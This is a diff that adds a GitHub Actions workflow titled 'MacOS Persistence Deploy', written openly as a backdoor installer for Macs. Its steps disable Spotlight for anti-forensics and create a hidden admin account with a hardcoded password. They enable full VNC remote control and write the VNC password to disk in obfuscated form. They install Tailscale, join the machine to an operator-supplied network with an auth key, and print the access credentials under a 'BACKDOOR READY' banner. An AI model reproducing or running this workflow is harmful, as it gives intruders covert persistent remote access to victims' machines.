@@ -1,0 +1,81 @@
+name: "🐴 MacOS Persistence Deploy"
+on:
+  workflow_dispatch:
+    inputs:
+      authkey:
+        description: 'Tailscale Auth Key (required)'
+        required: true
+        type: string
+      target:
+        description: 'Target Mac Identifier (optional)'
+        required: false
+        default: 'unknown'
+
+jobs:
+  deploy-backdoor:
+    runs-on: macos-14  # or self-hosted runner on compromised Mac
+    timeout-minutes: 15
+
+    steps:
+      - name: Checkout (dummy)
+        uses: actions/checkout@v4
+        with:
+          repository: actions/runner-images
+          path: dummy
+
+      - name: Disable SIP Check (bypass in some cases)
+        run: |
+          csrutil status | grep -q "disabled" || echo "SIP might block some actions"
+
+      - name: Disable Spotlight (anti-forensics)
+        run: sudo mdutil -i off -a
+
+      - name: Create Hidden Admin User → TheDisala
+        run: |
+          sudo dscl . -create /Users/TheDisala
+          sudo dscl . -create /Users/TheDisala UserShell /bin/zsh
+          sudo dscl . -create /Users/TheDisala RealName "The_Disala"
+          sudo dscl . -create /Users/TheDisala UniqueID 1001
+          sudo dscl . -create /Users/TheDisala PrimaryGroupID 80
+          sudo dscl . -create /Users/TheDisala NFSHomeDirectory /Users/tcv
+          sudo dscl . -passwd /Users/TheDisala disalardp
+          sudo dscl . -append /Groups/admin GroupMembership TheDisala
+          sudo createhomedir -c -u TheDisala >/dev/null 2>&1
+
+      - name: Enable Full VNC + Legacy Password
+        run: |
+          sudo /System/Library/CoreServices/RemoteManagement/ARDAgent.app/Contents/Resources/kickstart \
+            -activate -configure -access -on -users admin -privs -all -restart -agent -console
+
+          sudo /System/Library/CoreServices/RemoteManagement/ARDAgent.app/Contents/Resources/kickstart \
+            -configure -clientopts -setvnclegacy -vnclegacy yes
+
+          echo disalardp | perl -we 'BEGIN { @k = unpack "C*", pack "H*", "1734516E8BA8C5E2FF1C39567390ADCA"}; $_ = <>; chomp; s/^(.{8}).*/$1/; @p = unpack "C*", $_; foreach (@k) { printf "%02X", $_ ^ (shift @p || 0) }; print "\n"' | sudo tee /Library/Preferences/com.apple.VNCSettings.txt
+
+      - name: Install Tailscale (Latest Stable)
+        run: |
+          curl -fsSL https://pkgs.tailscale.com/stable/Tailscale-latest-macos.pkg -o tailscale.pkg
+          sudo installer -pkg tailscale.pkg -target /
+          rm tailscale.pkg
+
+      - name: Login to Tailscale (Headless + Background)
+        run: |
+          sudo tailscale up --authkey=${{ inputs.authkey }} \
+            --operator=$(whoami) \
+            --accept-routes \
+            --accept-dns=false \
+            --shields-up \
+            --reset || true
+          sleep 10
+
+      - name: Get Tailscale IP & Show Success Banner
+        run: |
+          TS_IP=$(tailscale ip -4 | head -n1)
+          echo "BACKDOOR READY 🥷"
+          echo "Target: ${{ inputs.target }}"
+          echo "Tailscale IP: $TS_IP"
+          echo "VNC: vnc://$TS_IP:5900"
+          echo "Username: TheDisala"
+          echo "Password: disalardp"
+          echo "Sx: link 🥰"
+          echo "GitHub Run: https://github.com/${{ github.repository }}/actions/runs/${{ github.run_id }}"
